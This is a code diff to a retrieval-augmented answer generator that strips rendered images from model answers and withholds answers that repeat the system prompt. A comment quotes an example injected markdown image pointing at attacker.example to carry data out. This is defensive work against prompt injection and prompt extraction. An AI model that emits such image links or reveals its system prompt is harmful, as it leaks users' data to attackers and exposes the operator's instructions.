@@ -22,6 +22,11 @@ The citation mapper keeps only what can be trusted:
 * any other answer without a valid citation is flagged ``no_valid_citations``: the client
   can warn that it is not grounded in a source.
 
+Before mapping (TASK-10.07): images are removed from the answer (a rendered image
+would fetch an attacker's URL), and an answer that repeats a sentence of the system
+prompt word for word is withheld (``WITHHELD_ANSWER``, status ``withheld``, no
+citations).
+
 The model's own failures (``LLMUnavailableError``, ``LLMRequestError``) propagate; an empty
 answer is one (``LLMUnavailableError``): it is never shown as "not found".
 """
@@ -32,10 +37,13 @@ from collections.abc import Sequence
 from dataclasses import dataclass, field
 from enum import StrEnum
 
+from app.core.logging import get_logger
 from app.rag.generation.context import BuiltContext, ContextBuilder, Source
-from app.rag.generation.prompts import NOT_FOUND_ANSWER, render_answer_prompt
+from app.rag.generation.prompts import ANSWER_PROMPT, NOT_FOUND_ANSWER, render_answer_prompt
 from app.rag.llm import LLMProvider, LLMUnavailableError, Usage
 from app.rag.retrieval.hydrate import RetrievedChunk
+
+logger = get_logger("cortex.answer")
 
 SNIPPET_CHARS = 300  # shown under the answer; the column allows 1000
 FILENAME_MAX = 255  # message_citations.document_filename
@@ -52,6 +60,50 @@ _LABEL = re.compile(r"S\s*(\d+)", re.IGNORECASE)
 class AnswerStatus(StrEnum):
     ANSWERED = "answered"
     NOT_FOUND = "not_found"
+    WITHHELD = "withheld"  # the model repeated its instructions (TASK-10.07)
+
+
+# Shown instead of an answer that repeats the system prompt.
+WITHHELD_ANSWER = "I can't share my instructions. Please ask a question about the documents."
+
+# Markdown images and HTML <img> tags: a rendered image fetches its URL, so an injected
+# ![x](https://attacker.example/?data=...) would send data out (TASK-10.07).
+_MARKDOWN_IMAGE = re.compile(r"!\[([^\]\n]*)\]\([^)\n]*\)")
+_HTML_IMAGE = re.compile(r"<\s*img\b[^>]*>", re.IGNORECASE)
+_SENTENCE_END = re.compile(r"(?<=[.:;])\s+")
+LEAK_PROBE_MIN_CHARS = 40
+
+
+def _normal(text: str) -> str:
+    return " ".join(text.split()).casefold()
+
+
+def _leak_probes(system: str) -> tuple[str, ...]:
+    """Distinctive sentences of the system prompt (not the not-found sentence, which an
+    answer may legitimately contain)."""
+    not_found = _normal(NOT_FOUND_ANSWER)
+    probes: list[str] = []
+    for line in system.splitlines():
+        for sentence in _SENTENCE_END.split(line.strip().removeprefix("- ")):
+            probe = _normal(sentence)
+            if len(probe) >= LEAK_PROBE_MIN_CHARS and probe not in not_found:
+                probes.append(probe)
+    return tuple(probes)
+
+
+_ANSWER_PROMPT_PROBES = _leak_probes(ANSWER_PROMPT.system)
+
+
+def leaks_prompt(text: str, probes: Sequence[str] = _ANSWER_PROMPT_PROBES) -> bool:
+    """True when the text repeats a sentence of the system prompt word for word (spacing and
+    case aside). A paraphrase is not caught: this is one layer, not a guarantee."""
+    answer = _normal(text)
+    return any(probe in answer for probe in probes)
+
+
+def strip_images(text: str) -> str:
+    """Markdown images become their alt text; HTML <img> tags disappear."""
+    return _HTML_IMAGE.sub("", _MARKDOWN_IMAGE.sub(r"\1", text))
 
 
 @dataclass(frozen=True, slots=True)
@@ -197,9 +249,15 @@ class AnswerGenerator:
         completion = await self._llm.complete(
             prompt.messages, max_tokens=self._max_tokens, temperature=self._temperature
         )
-        if not completion.text.strip():
+        text = strip_images(completion.text)
+        if not text.strip():
             raise LLMUnavailableError("The language model returned an empty answer.")
-        mapped = map_citations(completion.text, context)
+        if leaks_prompt(text):
+            # Never the answer's text in the log: it holds the leaked instructions.
+            logger.warning("answer.withheld", reason="prompt_leak", model=completion.model)
+            mapped = MappedAnswer(WITHHELD_ANSWER, AnswerStatus.WITHHELD, [], [])
+        else:
+            mapped = map_citations(text, context)
         return Answer(
             text=mapped.text,
             status=mapped.status,
